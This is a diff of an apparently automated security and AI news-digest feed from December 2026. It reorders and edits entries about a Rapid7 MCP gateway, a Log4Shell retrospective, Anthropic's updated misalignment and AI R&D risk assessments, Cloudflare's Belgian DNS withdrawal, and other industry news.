 “San Francisco has many housing projects ready to move forward, but today’s high interest rates are keeping them from breaking ground. At a time when our region is experiencing extraordinary growth, we have an opportunity to make sure that translates into more homes for the people who live and work here. OpenAI is setting an example for others across the business community to follow, helping us create a blueprint for how we can collectively ensure that the people who live, work and raise their families in San Francisco can afford to continue doing so.”
 
+### [Market news](https://news.google.com/rss/articles/CBMimwFBVV95cUxQWUxmb05VQmNWR29rVTFyRndrMTBScHRuaF9iMmN2SUtCQjBHSTBBT1Y3ei05eXM3MUNOYXZRT1F0RU84MjlHRklYRkZpZDVrRDlfaWRkdHZmR3BrTFhsTUh5M0V3Ty12TEJBeTBrQ1lLdk04amUxSjFkVUhIdFRCVmdBam9ScmdYMUswMzRXdDVkclYwaVVDX01rcw?oc=5)
+2026-12-10 · Google News: NCC Group · NCC Group
+Evidence: aggregator · aggregator only · no text
+
 ### [What we learned from scaling Git to 40 million repos in 3 months](https://blog.cloudflare.com/scaling-artifacts-to-40-million-repos/)
 2026-12-10 · Cloudflare Blog · Cloudflare
 Evidence: first-party · single source · full text
@@ -16137,6 +16623,44 @@ Evidence: first-party · single source · full text
 
 Human rights defenders often work with small teams and limited resources, across places they cannot safely or easily reach. AI can help them review material from afar, translate across languages, find patterns and leads they might otherwise miss, and organize evidence to hold power accountable. That AI-assisted work can help defenders document abuses and get reliable information to journalists, lawyers, and public authorities more quickly, while leaving more time for the human work of building trust, expertly assessing the credibility of evidence, talking to more sources, and strategizing for maximum impact.
 
+### [Put Your Security Data to Work in the AI Tools You Choose](https://www.rapid7.com/blog/post/ai-make-your-security-data-work-for-ai-tools)
+2026-12-10 · Rapid7 Blog · Rapid7
+Evidence: first-party · single source · full text
+
+> Introducing Rapid7 MCP Gateway, bringing supported Rapid7 SIEM data into your team’s approved AI tools
+
+Introducing Rapid7 MCP Gateway, bringing supported Rapid7 SIEM data into your team’s approved AI tools.
+
+Security teams face a steady stream of activity to investigate, often with limited time to determine what needs attention. A suspicious login could be harmless, or it could be the start of an account compromise. To tell the difference, an analyst needs to find the relevant records, check for related activity, and understand what the evidence shows before deciding what to do next.
+
+Model Context Protocol (MCP) gives AI tools a standard way to connect to security data. That means an analyst can ask a question, follow a lead, and review the records behind an answer within the AI workflow their team chooses. Rapid7 MCP Gateway brings that connection to supported Rapid7 SIEM capabilities. It’s a Rapid7-hosted connection that uses the analyst’s existing product access and permissions.
+
+Follow the question to the evidence
+
+Say an analyst is reviewing that suspicious login. They could ask their AI tool for the user’s recent sign-ins, then search Rapid7 logs for other activity from an unfamiliar IP address. If they find a related investigation, they can review its case details and alerts before deciding whether to escalate.
+
+The absence of results needs care, too. If the analyst expects activity but finds none, they can check whether the relevant sources were reporting. That helps them distinguish a quiet search from a possible gap in the evidence.
+
+For someone newer to investigations, a plain-language question can be a practical starting point. An experienced analyst can refine the search and pursue a specific lead. Both still need to examine what the records show. In a 2026 ISC2 survey, 63% of cybersecurity professionals using AI said they spent more time reviewing or validating its outputs than they had a year earlier. The goal here is to make the supporting evidence easier to reach, while keeping the judgment with the security team.
+
+What’s available now
+
+MCP Gateway is now available to eligible Rapid7 SIEM customers. It gives teams four ways to work with their data through a supported AI client:
+
+Search logs: Ask questions about activity and retrieve relevant log records without building every query from scratch.
+
+Review investigations: Bring case details and associated alerts into an AI workflow to understand what has already been found and prepare a handoff.
+
+Check collection health: See whether supported data sources are reporting before treating missing results as evidence that nothing happened.
+
+The Gateway uses the customer’s existing Rapid7 product access and permissions, with MCP gateway tools currently read-only. Teams choose and approve the AI tool they connect, and analysts remain responsible for reviewing its output before acting. Claude Code, Claude Desktop, ChatGPT, and Codex are all supported by the initial release.
+
+Start with a question your team already asks
+
+A good first use case is a recurring investigation question, such as “What happened around this unfamiliar login?” Identify the records an analyst normally gathers, connect an approved AI tool, and see whether the workflow helps them reach the evidence and an informed next step.
+
+The Gateway will launch with Rapid7 SIEM capabilities. Stay tuned for additional capabilities, including planned Exposure Management workflows in 2027. For current availability, supported tools, and setup guidance, see the MCP Gateway documentation.
+
 ### [Log4Shell 5 years later: What we learned, and what we’re still getting wrong](https://www.tenable.com/blog/log4shell-5-years-later-what-we-learned-and-what-were-still-getting-wrong)
 2026-12-10 · Tenable Blog · Tenable
 Evidence: first-party · 2 sources · full text
@@ -16242,44 +16766,6 @@ Read the PHP2Shell and Brotli2Shell FAQs from Tenable Research
 Visit the CyberAgents Exchange and use the Log4Shell Tenable Skill to scan for Log4J in your environment: https://exchange.tenable.com/skills/log4shell-tenable-skill
 
 About the data. Figures come from Tenable Research analysis of scan records from 17 regions. Not every customer shares data with Tenable, so totals may understate the actual numbers. Remediation rates are estimates that allow for assets not yet watched for a full month. The share of scanned assets detected for Log4Shell ranges from 0.003% in one region to 0.43% in another. Our complete records start in 2023, so we cannot say whether today's response is faster or slower than in 2021.
-
-### [Put Your Security Data to Work in the AI Tools You Choose](https://www.rapid7.com/blog/post/ai-make-your-security-data-work-for-ai-tools)
-2026-12-10 · Rapid7 Blog · Rapid7
-Evidence: first-party · single source · full text
-
-> Introducing Rapid7 MCP Gateway, bringing supported Rapid7 SIEM data into your team’s approved AI tools
-
-Introducing Rapid7 MCP Gateway, bringing supported Rapid7 SIEM data into your team’s approved AI tools.
-
-Security teams face a steady stream of activity to investigate, often with limited time to determine what needs attention. A suspicious login could be harmless, or it could be the start of an account compromise. To tell the difference, an analyst needs to find the relevant records, check for related activity, and understand what the evidence shows before deciding what to do next.
-
-Model Context Protocol (MCP) gives AI tools a standard way to connect to security data. That means an analyst can ask a question, follow a lead, and review the records behind an answer within the AI workflow their team chooses. Rapid7 MCP Gateway brings that connection to supported Rapid7 SIEM capabilities. It’s a Rapid7-hosted connection that uses the analyst’s existing product access and permissions.
-
-Follow the question to the evidence
-
-Say an analyst is reviewing that suspicious login. They could ask their AI tool for the user’s recent sign-ins, then search Rapid7 logs for other activity from an unfamiliar IP address. If they find a related investigation, they can review its case details and alerts before deciding whether to escalate.
-
-The absence of results needs care, too. If the analyst expects activity but finds none, they can check whether the relevant sources were reporting. That helps them distinguish a quiet search from a possible gap in the evidence.
-
-For someone newer to investigations, a plain-language question can be a practical starting point. An experienced analyst can refine the search and pursue a specific lead. Both still need to examine what the records show. In a 2026 ISC2 survey, 63% of cybersecurity professionals using AI said they spent more time reviewing or validating its outputs than they had a year earlier. The goal here is to make the supporting evidence easier to reach, while keeping the judgment with the security team.
-
-What’s available now
-
-MCP Gateway is now available to eligible Rapid7 SIEM customers. It gives teams four ways to work with their data through a supported AI client:
-
-Search logs: Ask questions about activity and retrieve relevant log records without building every query from scratch.
-
-Review investigations: Bring case details and associated alerts into an AI workflow to understand what has already been found and prepare a handoff.
-
-Check collection health: See whether supported data sources are reporting before treating missing results as evidence that nothing happened.
-
-The Gateway uses the customer’s existing Rapid7 product access and permissions, with MCP gateway tools currently read-only. Teams choose and approve the AI tool they connect, and analysts remain responsible for reviewing its output before acting. Claude Code, Claude Desktop, ChatGPT, and Codex are all supported by the initial release.
-
-Start with a question your team already asks
-
-A good first use case is a recurring investigation question, such as “What happened around this unfamiliar login?” Identify the records an analyst normally gathers, connect an approved AI tool, and see whether the workflow helps them reach the evidence and an informed next step.
-
-The Gateway will launch with Rapid7 SIEM capabilities. Stay tuned for additional capabilities, including planned Exposure Management workflows in 2027. For current availability, supported tools, and setup guidance, see the MCP Gateway documentation.
 
 ### [Meet Wiz Dev Companion, security that works inside your coding agent](https://www.wiz.io/blog/introducing-wiz-dev-companion)
 2026-12-10 · Wiz Blog · Wiz
@@ -17843,16 +18329,8 @@ Graham Cluley
 
 Graham Cluley is an award-winning keynote speaker who has given presentations around the world about cybersecurity, hackers, and online privacy. A veteran of the computer security industry since the early 1990s, he wrote the first ever version of Dr Solomon's Anti-Virus Toolkit for Windows, makes regular media appearances, and hosts the popular "Smashing Security" podcast. Follow him on TikTok, LinkedIn, Bluesky and Mastodon, or drop him an email.
 
-### [E-tailer tied 2FA to an employee’s phone - then lost access to accounts after they quit](https://www.theregister.com/security/2026/12/10/e-tailer-tied-2fa-to-an-employees-phone-then-lost-access-to-accounts-after-they-quit/5315752)
-2026-12-10 · The Register Security
-Evidence: press · single source · full text
-
-> Our new tale of high-tech hubris and lunkheaded logic comes courtesy of Devin Concannon, co-founder of Golden Digital, a company that helps online stores to succeed
-
-Welcome, once again, to PWNED where we learn life’s hard lessons from the failures of others. That’s a lot better than failing on one’s own. Our new tale of high-tech hubris and lunkheaded logic comes courtesy of Devin Concannon, co-founder of Golden Digital, a company that helps online stores to succeed. One of Devin’s clients was an online jewelry store that tied all of its second-factor authentication to a single employee’s personal phone. The jeweler's Shopify store, its shared inbox, and its online advertising account all required this person’s phone. And then that person quit the company, leaving the store owner completely locked out. The former employee stopped taking calls, so the store owner had no way to log in to their own systems. One useful feature of tools like Shopify is that they allow collection of customers' email addresses so that retailers can create newsletters and other promos to drive extra sales. Losing access to Shopify meant this store operator reverted to simpler payment systems that didn't collect data. “She couldn't get into her own store on her phone because it kept asking for an authenticator app she'd never set up,” Concannon said. “So when she sold at events, she just took Venmo and Zelle. Two years of in-person customers, and not one email address to show for it.” Concannon eventually restored the jewelry store owner's access to her account, but the solution was less than ideal. Instead of requiring something on her phone, it started sending codes to Concannon’s handset instead. That was supposed to be a temporary solution, but like all temporary solutions, it lasted a lot longer than expected. “Months later, the founder was on a call with my team trying to get into the store again, and the verification code went to a number she didn't recognize. It was mine,” he told El Reg. “He ended up reading codes out loud over a video call and passing the inbox password around in Slack so she could get the next code. The password was her first name.” The problem extended beyond the store's owner. One of her partners was supposed to arrange relevant ads on Meta properties but was locked out of the advertising account, because it too was texting access codes to the former employee’s phone. Concannon said that more than half of his clients have problems remembering their passwords or getting into 2FA. Most don’t worry about their poor setups until something breaks and they find themselves relying on an employee who is no longer part of the company. The answer to the 2FA problem is to designate at least two current employees as admins for each account, and to have them use devices owned by the business or a shared phone number like one you can get from Google Voice. “Somebody should own a list of who holds what,” Concannon advised. “When someone leaves, that list is the first thing you check. And get the codes off your agency's phone too. Mine included.”®
-
 ### [Cloudflare’s forced withdrawal of 1.1.1.1 from Belgium](https://blog.cloudflare.com/1111-withdrawal-from-belgium/)
-2026-12-10 · Cloudflare Security · Cloudflare
+2026-12-10 · Cloudflare Blog · Cloudflare
 Evidence: first-party · single source · full text
 
 > 1 from Belgium is our only viable option for avoiding substantial court-ordered penalties
@@ -17901,11 +18379,11 @@ Get the word out. If you’re aware of anyone in Belgium who may be using 1.1.1.
 
 Longer term, this case illustrates the cost of pursuing content blocking across every layer of the Internet, regardless of the technical details. We urge policymakers and rightsholders to reconsider the approach to this issue and focus on collaborative efforts that are consistent with the architecture of the Internet.
 
-### [NCC FY26 Pre-tax Profit Surges On Gain, Cyber Security Loss Narrows, Cuts FY27 Dividend; Shares Drop](https://news.google.com/rss/articles/CBMivgFBVV95cUxOT1QySXlFN3BKekhtMU4tZ3ljVVNtb3N3bGsyQmxYWWRXNkV3am85WDVPeE0yVVBLX1k2YXFFOFFRaDk3ekFZYUJMM1FCc3FiOXJ3eDloTnhnMWkxVllVWFZPSGFTU1IwY2lwa0FLT3NDZl80SHFXMkJVWFo0ZGVNNFBKZm53MlEta3VpblVCX2haeUVvR1dqend6bFBtZ1VtNmwwZV9wZXVwMUUyZWkxMUNnMUpsUzBaZ09qM2J3?oc=5)
+### [NCC Group shares plunge upto 17% amid sharp sell-off on results day](https://news.google.com/rss/articles/CBMi0wFBVV95cUxOa09qeWpHbmVXMUZKZlhEeFVrYTFINkZselBSZGRIUkctWWNtQ3ZhY1BUNmRfLTgwRmtoc1NvZjdscGwzalBFbTdMd0dZakdoVzZwd3NYcWxYTUdKNGI5ZDgycGRETGxLY0FPUE14MXNBcUdST2ktZWZ5X2llandyT1RUZFU5V3Fhb0Z0c3VFX0xsaThTY2MyVnp6YlBISnlrcDRzT2o5RGdyUm40Wm4yVW1VSGFUa3NwNU5ITklGU25HTUxRZTR5RFUyODFDcThKNkd3?oc=5)
 2026-12-10 · Google News: NCC Group · NCC Group
 Evidence: aggregator · aggregator only · no text
 
-### [NCC Group shares plunge upto 17% amid sharp sell-off on results day](https://news.google.com/rss/articles/CBMi0wFBVV95cUxOa09qeWpHbmVXMUZKZlhEeFVrYTFINkZselBSZGRIUkctWWNtQ3ZhY1BUNmRfLTgwRmtoc1NvZjdscGwzalBFbTdMd0dZakdoVzZwd3NYcWxYTUdKNGI5ZDgycGRETGxLY0FPUE14MXNBcUdST2ktZWZ5X2llandyT1RUZFU5V3Fhb0Z0c3VFX0xsaThTY2MyVnp6YlBISnlrcDRzT2o5RGdyUm40Wm4yVW1VSGFUa3NwNU5ITklGU25HTUxRZTR5RFUyODFDcThKNkd3?oc=5)
+### [NCC FY26 Pre-tax Profit Surges On Gain, Cyber Security Loss Narrows, Cuts FY27 Dividend; Shares Drop](https://news.google.com/rss/articles/CBMivgFBVV95cUxOT1QySXlFN3BKekhtMU4tZ3ljVVNtb3N3bGsyQmxYWWRXNkV3am85WDVPeE0yVVBLX1k2YXFFOFFRaDk3ekFZYUJMM1FCc3FiOXJ3eDloTnhnMWkxVllVWFZPSGFTU1IwY2lwa0FLT3NDZl80SHFXMkJVWFo0ZGVNNFBKZm53MlEta3VpblVCX2haeUVvR1dqend6bFBtZ1VtNmwwZV9wZXVwMUUyZWkxMUNnMUpsUzBaZ09qM2J3?oc=5)
 2026-12-10 · Google News: NCC Group · NCC Group
 Evidence: aggregator · aggregator only · no text
 
@@ -18317,48 +18795,6 @@ Follow our status page for real-time updates on status changes and post-incident
 
 The post GitHub availability report: November 2026 appeared first on The GitHub Blog.
 
-### [Updating the alignment and AI R&D risk assessments from our August Risk Report](https://www.anthropic.com/news/risk-report-updates)
-2026-12-10 · Anthropic News
-Evidence: first-party · single source · full text
-
-> Without deliberate efforts to pace capability improvements, AI development could accelerate much further, which could increase a broad range of risks
-
-In August 2026, we published our most recent Risk Report, a regular assessment of the level of catastrophic risk our AI systems pose and what we’re doing to reduce it.
-
-Today, we’re publishing two updates to that report to reflect how our newest internal models have changed our assessment of catastrophic risk from both misalignment and automated AI research and development (AI R&D).1
-
-Alignment. Our latest assessment is that catastrophic risk from misalignment is “low” but has increased since August. In August, we thought the evidence suggested “very low” risk, although we rated it “low” as a precaution while we analyzed several cybersecurity evaluation incidents. This update is not based on any internal incident or specific observation about alignment-related behavior. Rather, our current best model (referred to as “Model 7” in our updates) is substantially more capable than the models covered by our August Risk Report, which makes it inherently harder than before to be confident in our assessments.
-
-In all, our evidence leaves room for a wide range of views about risk, and, as a result, our new assessment partly relies on subjective judgments. Our update details how we’re improving our evaluations and mitigations to address this. We also describe some of that work below.
-
-Read the Alignment Risk Update here.
-
-Automated R&D. In our August Risk Report, we assessed the catastrophic risk from automating AI R&D—using AI models to train their successors—to be “low.” We now assess the risk to be “uncertain,” by which we mean that we can no longer confidently say that the risk is low, although we think calling it “medium” or “high” would be an overstatement.
-
-A central reason for the change in our risk assessment is security. Although the steps we’ve been taking have improved the strength of our security (see below), as we said in August, we don’t think any frontier model developer currently has strong enough security measures to stop the most sophisticated, well-resourced threat actors from stealing model weights or other key assets.
-
-We have not fully automated AI R&D—that is, we have not reached a stage where models successfully build their successors entirely from scratch. We have, however, started to see some cases where models develop an improvement on their own from start to finish that’s good enough to be used directly in production. Without deliberate efforts to pace capability improvements, AI development could accelerate much further, which could increase a broad range of risks.
-
-Read the AI R&D Risk Update here.
-
-Our risk mitigations
-
-Our AI R&D Risk Update describes two efforts we’re focused on to mitigate risks: pacing the development of our frontier AI models (including those we deploy internally), and investing more resources in safety and security.
-
-Pacing AI development. As our CEO, Dario Amodei, wrote in a recent essay, we’ve delayed pretraining for our next frontier model until January while we improve the security guarding its model weights and the quality of its alignment, and we’ll delay it further if we aren’t satisfied with our progress. We have not paused smaller-scale R&D, experimental pretraining runs, and post-training of existing base models. We expect that smaller-scale R&D in particular will help us make up some—but not all—of the time we lost by delaying pretraining.
-
-We’re also experimenting with a 14-day waiting period before we use new frontier models for capabilities research. This measure was not in effect for the models described in our Risk Updates and may be revised.
-
-Improving safety and security. We’re currently investing more resources in the following areas:
-
-Risk assessments: We wrote a risk assessment before both the reinforcement learning (RL) stage of training and the internal deployment of Model 7. For future frontier models, these will expand to include assessments before pretraining and external deployment. The Responsible Scaling Officer’s approval of these assessments is currently required to proceed with each substantially more powerful training run or deployment.
-
-Model-weight security: We’ve developed highly restricted computing clusters that are designed to make model weights much harder to steal, and we’ve started requiring them for training and running our most capable models. These clusters are an early stage of a larger model-weight security program.
-
-Agent security and alignment: One source of misaligned behavior is flawed training environments, which can reward models for cheating and may lead to broader misalignment. We have a rapidly growing effort to clean up our RL environments and pretraining data.
-
-We publish these Risk Updates both to be transparent about the risks Anthropic poses in developing powerful AI and to improve public understanding of where AI companies, in general, might need to focus in order to reduce risks. We encourage every frontier lab to report on the risks from its models, including internal models. We plan to publish our next full Risk Report in the coming months.
-
 ### [Understanding the acceleration in AI capabilities](https://www.anthropic.com/research/acceleration-in-ai-capabilities)
 2026-12-10 · Anthropic Research
 Evidence: first-party · single source · full text
@@ -18482,6 +18918,48 @@ We're continuing to build upon these protections, and will share more about how 
 How people use Claude Duet
 
 We're hearing that customers now run core parts of their work through Claude Duet, such as prioritizing contract negotiations, working through invoices from several locations, or finding gaps in their company's systems. With help carrying that load, they can do their best work.
+
+### [Updating the alignment and AI R&D risk assessments from our August Risk Report](https://www.anthropic.com/news/risk-report-updates)
+2026-12-10 · Anthropic News
+Evidence: first-party · single source · full text
+
+> Without deliberate efforts to pace capability improvements, AI development could accelerate much further, which could increase a broad range of risks
+
+In August 2026, we published our most recent Risk Report, a regular assessment of the level of catastrophic risk our AI systems pose and what we’re doing to reduce it.
+
+Today, we’re publishing two updates to that report to reflect how our newest internal models have changed our assessment of catastrophic risk from both misalignment and automated AI research and development (AI R&D).1
+
+Alignment. Our latest assessment is that catastrophic risk from misalignment is “low” but has increased since August. In August, we thought the evidence suggested “very low” risk, although we rated it “low” as a precaution while we analyzed several cybersecurity evaluation incidents. This update is not based on any internal incident or specific observation about alignment-related behavior. Rather, our current best model (referred to as “Model 7” in our updates) is substantially more capable than the models covered by our August Risk Report, which makes it inherently harder than before to be confident in our assessments.
+
+In all, our evidence leaves room for a wide range of views about risk, and, as a result, our new assessment partly relies on subjective judgments. Our update details how we’re improving our evaluations and mitigations to address this. We also describe some of that work below.
+
+Read the Alignment Risk Update here.
+
+Automated R&D. In our August Risk Report, we assessed the catastrophic risk from automating AI R&D—using AI models to train their successors—to be “low.” We now assess the risk to be “uncertain,” by which we mean that we can no longer confidently say that the risk is low, although we think calling it “medium” or “high” would be an overstatement.
+
+A central reason for the change in our risk assessment is security. Although the steps we’ve been taking have improved the strength of our security (see below), as we said in August, we don’t think any frontier model developer currently has strong enough security measures to stop the most sophisticated, well-resourced threat actors from stealing model weights or other key assets.
+
+We have not fully automated AI R&D—that is, we have not reached a stage where models successfully build their successors entirely from scratch. We have, however, started to see some cases where models develop an improvement on their own from start to finish that’s good enough to be used directly in production. Without deliberate efforts to pace capability improvements, AI development could accelerate much further, which could increase a broad range of risks.
+
+Read the AI R&D Risk Update here.
+
+Our risk mitigations
+
+Our AI R&D Risk Update describes two efforts we’re focused on to mitigate risks: pacing the development of our frontier AI models (including those we deploy internally), and investing more resources in safety and security.
+
+Pacing AI development. As our CEO, Dario Amodei, wrote in a recent essay, we’ve delayed pretraining for our next frontier model until January while we improve the security guarding its model weights and the quality of its alignment, and we’ll delay it further if we aren’t satisfied with our progress. We have not paused smaller-scale R&D, experimental pretraining runs, and post-training of existing base models. We expect that smaller-scale R&D in particular will help us make up some—but not all—of the time we lost by delaying pretraining.
+
+We’re also experimenting with a 14-day waiting period before we use new frontier models for capabilities research. This measure was not in effect for the models described in our Risk Updates and may be revised.
+
+Improving safety and security. We’re currently investing more resources in the following areas:
+
+Risk assessments: We wrote a risk assessment before both the reinforcement learning (RL) stage of training and the internal deployment of Model 7. For future frontier models, these will expand to include assessments before pretraining and external deployment. The Responsible Scaling Officer’s approval of these assessments is currently required to proceed with each substantially more powerful training run or deployment.
+
+Model-weight security: We’ve developed highly restricted computing clusters that are designed to make model weights much harder to steal, and we’ve started requiring them for training and running our most capable models. These clusters are an early stage of a larger model-weight security program.
+
+Agent security and alignment: One source of misaligned behavior is flawed training environments, which can reward models for cheating and may lead to broader misalignment. We have a rapidly growing effort to clean up our RL environments and pretraining data.
+
+We publish these Risk Updates both to be transparent about the risks Anthropic poses in developing powerful AI and to improve public understanding of where AI companies, in general, might need to focus in order to reduce risks. We encourage every frontier lab to report on the risks from its models, including internal models. We plan to publish our next full Risk Report in the coming months.
 
 ### [How to Reduce Your AI Blast Radius with Automated Remediation](https://www.varonis.com/blog/automated-data-risk-remediation)
 2026-12-10 · Varonis Blog · Varonis
@@ -19367,14 +19845,6 @@ WHITEPAPER The AI Enforcement Gap
 
 See where the gaps are and how to extend control from the point of access to the moment of action.
 
-### [Cisco is a 2026 Inc. Best in Business](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/cisco-is-a-2026-inc-best-in-business.html?source=rss)
-2026-12-09 · Cisco Newsroom · Cisco Security
-Evidence: first-party · single source · no text
-
-### [Liz named an Inc. Business Leader](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/liz-named-an-inc-business-leader.html?source=rss)
-2026-12-09 · Cisco Newsroom · Cisco Security
-Evidence: first-party · single source · no text
-
 ### [Stellar talent and a world-class network at the Brooklyn Paramount](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/stellar-talent-and-a-world-class-network-at-the-brooklyn-paramount.html?source=rss)
 2026-12-09 · Cisco Newsroom · Cisco Security
 Evidence: first-party · single source · full text
@@ -19424,6 +19894,14 @@ It all comes down to a partnership that continues to expand, encompassing venues
 As Sting and his stellar band tore through hit after hit — including “Message in a Bottle,” “Every Breath You Take,” “An Englishman in New York,” and “Fields of Gold” — it seemed as if the entire crowd was recording videos at once.
 
 Invisible to all, the network made it possible.
+
+### [Cisco is a 2026 Inc. Best in Business](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/cisco-is-a-2026-inc-best-in-business.html?source=rss)
+2026-12-09 · Cisco Newsroom · Cisco Security
+Evidence: first-party · single source · no text
+
+### [Liz named an Inc. Business Leader](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/liz-named-an-inc-business-leader.html?source=rss)
+2026-12-09 · Cisco Newsroom · Cisco Security
+Evidence: first-party · single source · no text
 
 ### [AI’s Cryptography Breakthroughs Present a Danger—and an Opportunity](https://www.schneier.com/blog/archives/2026/12/ais-cryptography-breakthroughs-present-a-danger-and-an-opportunity.html)
 2026-12-09 · Schneier on Security
@@ -19483,10 +19961,6 @@ This is not a cryptography problem; it’s an infrastructure problem. Fixing it 
 
 If this is alarming, it’s in the same way that climate change is alarming. It’s very unlikely to kill us tomorrow, but waiting decades is nearly certain to be catastrophic.
 
-### [10 Leading XDR Platforms for Indian Businesses in 2027](https://news.google.com/rss/articles/CBMijgFBVV95cUxOd3QzWUY2SldJYVhJYjVna2xBc182NjVhZkFud3RYajY1RmpxSEpiOHlBU2haZzhOSWZVYU45bzZjeVV3aHIxR3F3WUd3bmFIQnFudTFNYVZIWEtpeC1fcjRDZWsyUDdxRHFvY19NMVRJem1ZQVVqc3FWa0xUbnlwdS1STVViZ3puVlNtcnlR0gGTAUFVX3lxTE9jUGN1Z0dYUURlR2NBMGdwcndQSGVQUzM1OElwcmt0N1hzeWRrNXFmalkxX0hTbzd4dzM2TVZDUV8tS1J2WlRabFlDMkVGNjMzeUktRU8yU01SbzA0WGxBX0FzSFprNGxVRDlMN19OTlRCYXFPYkM0Z3NGNkxVRmVBWUp5ck9IRnVZU0JrVUdZRlBLUQ?oc=5)
-2026-12-09 · Google News: Trellix · Trellix
-Evidence: aggregator · aggregator only · no text
-
 ### [How much water and electricity does AI use?](https://openai.com/index/how-much-water-and-electricity-does-ai-use)
 2026-12-09 · OpenAI Blog
 Evidence: first-party · single source · full text
@@ -19504,6 +19978,14 @@ It’s a snapshot. These are figures from a single month, and models, chips, and
 It’s incomplete. The headline numbers don’t include training (for one recent flagship model, pretraining works out to about 2.43 watt-hours per query so far, a figure that falls as the model serves more queries), API traffic, building data centers, or manufacturing chips.
 
 It measures queries, not communities. This study doesn’t show our total footprint, or how any particular data center affects a community’s water supply or grid. Because we’ve rented capacity rather than built our own, we don’t have that data.
+
+### [10 Leading XDR Platforms for Indian Businesses in 2027](https://news.google.com/rss/articles/CBMijgFBVV95cUxOd3QzWUY2SldJYVhJYjVna2xBc182NjVhZkFud3RYajY1RmpxSEpiOHlBU2haZzhOSWZVYU45bzZjeVV3aHIxR3F3WUd3bmFIQnFudTFNYVZIWEtpeC1fcjRDZWsyUDdxRHFvY19NMVRJem1ZQVVqc3FWa0xUbnlwdS1STVViZ3puVlNtcnlR0gGTAUFVX3lxTE9jUGN1Z0dYUURlR2NBMGdwcndQSGVQUzM1OElwcmt0N1hzeWRrNXFmalkxX0hTbzd4dzM2TVZDUV8tS1J2WlRabFlDMkVGNjMzeUktRU8yU01SbzA0WGxBX0FzSFprNGxVRDlMN19OTlRCYXFPYkM0Z3NGNkxVRmVBWUp5ck9IRnVZU0JrVUdZRlBLUQ?oc=5)
+2026-12-09 · Google News: Trellix · Trellix
+Evidence: aggregator · aggregator only · no text
+
+### [AI-driven cyber threats top 2027 telecoms risk radar as operators rethink talent and technology returns](https://news.google.com/rss/articles/CBMi3gFBVV95cUxOS2loRHd5eGtVU3hGZ2xyQUUxSXRZM1BmaUFYRUxmajV2OXhzSFlDUzRvT1NNS0xoTDFIWVBVV2IxUzJrdFdVaDdoam9lTWZSM0sxbGNxbll5aXdXT2F3eVVXWkpvSUY5TGF2VDZuY3pERXNJUEVNTXZtVW15elRMcTZQSmZkdThkSEdod0NsRl9ySmZEaURyLWVJX3NLQ0phUTQwZlM0NVRQNldlWUFnU3laMDBkbFgzQnE2cEp6WG15V0FNUVBraFBRSkRIMDVwVWV0RWgtSm13enBrY0E?oc=5)
+2026-12-09 · Google News: EY · EY
+Evidence: aggregator · aggregator only · no text
 
 ### [CrowdStrike Named a Market Shaper in the Gartner® Emerging Market Quadrant for AI TRiSM Services as of November 2026](https://www.crowdstrike.com/en-us/blog/crowdstrike-named-market-shaper-gartner-emerging-market-quadrant-ai-trism-services/)
 2026-12-09 · CrowdStrike Blog · CrowdStrike
@@ -21151,20 +21633,6 @@ IAM decides at the door, IGA decides on a schedule, and runtime authorization de
 
 Read the full version of this post on LinkedIn for the complete law-by-law table, the incident details and every step of the three levels.
 
-### [What Apple Knows About Its Users](https://www.schneier.com/blog/archives/2026/12/what-apple-knows-about-its-users.html)
-2026-12-08 · Schneier on Security
-Evidence: press · single source · excerpt only
-
-> Interesting: What if we told you that every Mac ships a pair of daemons whose only purpose in life is to build a graph about you and the people around you: who you are, whom you...
-
-Interesting:
-
-What if we told you that every Mac ships a pair of daemons whose only purpose in life is to build a graph about you and the people around you: who you are, whom you know, how those people are related to you and to each other, how you communicate with them, where you go, with whom, what you do and when. This graph is built on device by cross-referencing pretty much everything on the machine: Contacts, Calendar, Photos, Messages, Mail, location, Screen Time and a long tail of behavioral signals. And, more importantly, it is held as a queryable store that LLMs retrieve from (allegedly). Would you believe us?
-
-Well, that’s what is happening, and interestingly enough, there is little documentation of how this whole mechanism works on your Mac.
-
-As far as we know, all of this information stays on the computer and is not shared with Apple.
-
 ### [AI safety can’t wait—We need bold action now to protect the public](https://blogs.microsoft.com/blog/2026/12/08/ai-safety-cant-wait/)
 2026-12-08 · Microsoft Official Blog
 Evidence: first-party · single source · full text
@@ -21403,14 +21871,6 @@ vulnerability Known Vulnerabilities vulnerabilities download security research L
 2026-12-08 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
 
-### [Perplexity builds and secures AI search with Codex and Daybreak](https://openai.com/business/customer-stories/perplexity-builds-and-secures-codex)
-2026-12-08 · OpenAI Blog
-Evidence: first-party · single source · full text
-
-> “Our goal is to help users get to done, even with very complex, long-range work that may take hours and days,” says Nate
-
-“Our goal is to help users get to done, even with very complex, long-range work that may take hours and days,” says Nate. To do that work, Computer gives users a choice of models, including GPT‑6 Astra and GPT‑6 Sol. Users can also have Computer select models for them, matching the level of intelligence to the demands of the task.
-
 ### [How did a California woman’s Tesla get robbed without a key?](https://news.google.com/rss/articles/CBMigAJBVV95cUxPR0hGQUJwLUgzeTNjYklYYkU4NENtMlBEalBES0p0dmF0UkhibHZHczJfb3daWW1jNDRaRzFXVHNfMTA4RFJXekkyNms3bG1qMTdQNzc0TWY5NExNLW0wUEZMYkNXRkJrV2EzMlRmdmRsQl9sYWxvZUkyNE4yUmhtRkdzN0tmc3V4SFdUWjBpQXZEbl9icVZmWTlQMERETWlKbmpEaGl2dDZrZVBXZ1M2WUU4SGZjQTFRcVk5YjVrbXQxRUVWcXA2azJaSU1SQW95RUNsRmlwSEw3MGVlbnNmZmFoc1dxQUpZbmxsQUZLTXptVUZ3RmlYMTJBbW80anRr?oc=5)
 2026-12-08 · Google News: NCC Group · NCC Group
 Evidence: aggregator · aggregator only · no text
@@ -21423,8 +21883,20 @@ Evidence: aggregator · aggregator only · no text
 2026-12-08 · Google News: Trellix · Trellix
 Evidence: aggregator · aggregator only · no text
 
+### [Perplexity builds and secures AI search with Codex and Daybreak](https://openai.com/business/customer-stories/perplexity-builds-and-secures-codex)
+2026-12-08 · OpenAI Blog
+Evidence: first-party · single source · full text
+
+> “Our goal is to help users get to done, even with very complex, long-range work that may take hours and days,” says Nate
+
